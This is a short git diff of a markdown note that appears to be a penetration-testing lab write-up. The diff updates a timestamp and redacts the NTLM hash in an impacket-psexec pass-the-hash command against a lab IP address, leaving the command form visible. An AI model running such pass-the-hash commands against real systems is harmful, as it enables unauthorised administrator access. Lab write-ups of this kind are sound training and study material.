@@ -1,7 +1,7 @@
 ---
 publish: true
 created: 2026-12-03T01:47:44.988Z
-modified: 2026-12-05T08:59:57.962Z
+modified: 2026-12-07T23:26:48.851Z
 ---
 
 Initial Nmap Scan:
@@ -109,7 +109,7 @@ We come across a series of passwords in the file. Most notably, my first instinc
 
 This allowed us to gain a shell with impacket-psexec using Pass the Hash.
 ```
-impacket-psexec Administrator@10.129.91.48 -hashes aad3b435b51404eeaad3b435b51404ee:e0fb1fb85756c24235ff238cbe81fe00
+impacket-psexec Administrator@10.129.91.48 -hashes aad3b435b51404eeaad3b435b51404ee:<snip>
 ```
 
 ![](<attachments/Pasted image 20261204235842.png>)
